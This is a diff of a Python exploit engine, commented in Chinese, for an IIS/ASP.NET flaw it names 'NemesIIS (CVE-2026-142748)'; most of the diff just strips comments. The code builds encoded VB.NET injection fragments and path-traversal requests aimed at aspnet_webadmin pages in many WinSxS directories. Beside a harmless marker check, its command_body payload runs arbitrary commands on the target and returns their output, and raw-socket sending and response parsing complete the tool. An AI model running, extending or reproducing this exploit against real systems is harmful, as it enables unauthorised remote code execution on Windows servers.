@@ -1,4 +1,3 @@
-# -*- coding: utf-8 -*-
 """
 NemesIIS (CVE-2026-142748) 请求构造与原始收发引擎
 
@@ -19,9 +18,9 @@ import ssl
 import uuid
 from urllib.parse import urlsplit
 
-LS = "%E2%80%A8"          # U+2028 LINE SEPARATOR
-LQ = "%E2%80%9C"          # U+201C 左弯引号
-RQ = "%E2%80%9D"          # U+201D 右弯引号
+LS = "%E2%80%A8"
+LQ = "%E2%80%9C"
+RQ = "%E2%80%9D"
 
 _ENCODE_MAP = {
     "\u201c": LQ,
@@ -33,18 +32,12 @@ _ENCODE_MAP = {
     "%": "%25",
 }
 
-# WinSxS 中 aspnet_webadmin 的 default.aspx（无语言指令的压缩 ASPX，按 VB.NET 编译）
 WINSXS_DIRS = (
-    # x86：Server 2019 / 2016 内置 .NET Framework（官方评估介质实测）
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22",
-    # Server 2022 内置 4.8
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515",
-    # Server 2025 内置 4.8.1
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3",
-    # Windows 11 内置 4.8.1
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b",
-    # Win10 / Server 2016+ 离线安装包
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.551_none_e43af837be6f8353",
@@ -52,19 +45,16 @@ WINSXS_DIRS = (
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14928.17072_none_54c0ce049c17eb90",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14320.17035_none_b49003d23d027f4f",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_6659cc18553657c6",
-    # Win8.1 / Server 2012 R2 离线安装包
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9680.16462_none_2197a952a8096c9d",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9664.16426_none_1d363a66af05244f",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9648.17035_none_18da414ab5fbd672",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9632.17020_none_17cb7076b6ef78c3",
-    # Win8 / Server 2012 离线安装包
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9296.16561_none_01eacd562be8b2fc",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9280.16462_none_00dc74402cdc0819",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9264.16426_none_fc7b055433d7bfcb",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9248.17035_none_f81f0c383ace71ee",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_f7103b643bc2143f",
-    # amd64
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2",
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c",
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f",
@@ -86,12 +76,10 @@ WINSXS_DIRS = (
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9264.16426_none_b4cdce7d1f5b96c5",
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9248.17035_none_b071d561265248e8",
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_af63048d2745eb39",
-    # ARM64
     "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d71a83f25cbb9",
     "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_a9a411d0011704e1",
     "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9ee803f27e02",
 )
-
 
 def vb_encode(text):
     """把一段 VB.NET 源码转成可放进 URL 路径的百分号编码片段。
@@ -104,12 +92,10 @@ def vb_encode(text):
         out.append(_ENCODE_MAP.get(ch, ch))
     return "".join(out)
 
-
 def _wrap(lines):
     """拼接注入片段：以 :”,1) 闭合 #ExternalSource，末尾用单引号注释掉残余代码。"""
     body = [":\u201d,1)"] + list(lines) + ["'"]
     return vb_encode("\u2028".join(body))
-
 
 def _vb_str(text):
     """把任意命令文本转成 VB.NET 字符串表达式。
@@ -131,7 +117,6 @@ def _vb_str(text):
         parts.append("\u201c%s\u201d" % "".join(buf))
     return " & ".join(parts) if parts else "\u201c\u201d"
 
-
 def marker_body(nonce):
     """无害验证载荷：只写标记与主机名，不执行任何系统命令。"""
     return _wrap([
@@ -150,7 +135,6 @@ def marker_body(nonce):
         "#Const P=1",
         "#EndIf",
     ])
-
 
 def command_body(cmd, nonce):
     """命令执行载荷：在目标上执行任意命令，回显原始输出（保留换行）。
@@ -177,7 +161,6 @@ def command_body(cmd, nonce):
         "#EndIf",
     ])
 
-
 def build_path(winsxs_dir, body):
     """组装完整请求路径：无 Cookie 令牌 + 注入片段 + 8 级三点回溯 + WinSxS 页。"""
     return (
@@ -185,7 +168,6 @@ def build_path(winsxs_dir, body):
         + "/..." * 8 + "/Windows/WinSxS/" + winsxs_dir
         + "/default.aspx/" + "s" * 42 + "/..?" + "\\.." * 14 + "?x"
     )
-
 
 def build_request(target, path, host_header=None, user_agent=None):
     """构造原始 HTTP 请求（不经过任何客户端规范化）。"""
@@ -207,7 +189,6 @@ def build_request(target, path, host_header=None, user_agent=None):
     ).encode("ascii")
     port = parts.port or (443 if tls else 80)
     return parts.hostname, port, tls, raw
-
 
 def send_raw(host, port, tls, request, timeout=10.0, verify_tls=False):
     """向目标发送原始请求并读取完整响应字节。"""
@@ -237,7 +218,6 @@ def send_raw(host, port, tls, request, timeout=10.0, verify_tls=False):
         except Exception:
             pass
 
-
 def dechunk(body):
     out, rest = b"", body
     while rest:
@@ -251,7 +231,6 @@ def dechunk(body):
         out += rest[:size]
         rest = rest[size + 2:]
     return out
-
 
 def parse_response(raw):
     """拆分状态行、响应头、响应体。"""
@@ -278,13 +257,11 @@ def parse_response(raw):
         "raw": raw,
     }
 
-
 def header_value(resp, name):
     for k, v in resp["headers"]:
         if k.lower() == name.lower():
             return v
     return None
-
 
 def who_sent_400(body):
     """解读 400 响应由谁发出，用于区分 http.sys、IIS、WAF。"""
@@ -305,7 +282,6 @@ def who_sent_400(body):
         return "空响应体，通常由云 WAF/CDN 在回源前拦截"
     return None
 
-
 def short_component(name):
     """把 WinSxS 组件名压缩成便于阅读的形式，如 x86 4.0.15920.100。"""
     parts = name.split("_")
@@ -317,10 +293,8 @@ def short_component(name):
             break
     return "%s %s" % (arch, version)
 
-
 def new_nonce():
     return uuid.uuid4().hex[:8]
-
 
 def marker_hit(resp, nonce):
     """判断响应中是否出现代码执行标记。"""
@@ -332,7 +306,6 @@ def marker_hit(resp, nonce):
     if val and val.strip().lower() == nonce.lower():
         return "header", "X-NemesiIS: " + val.strip()
     return None, None
-
 
 def command_output(resp):
     """提取命令回显：优先响应体（保留换行），其次 Base64 响应头。"""
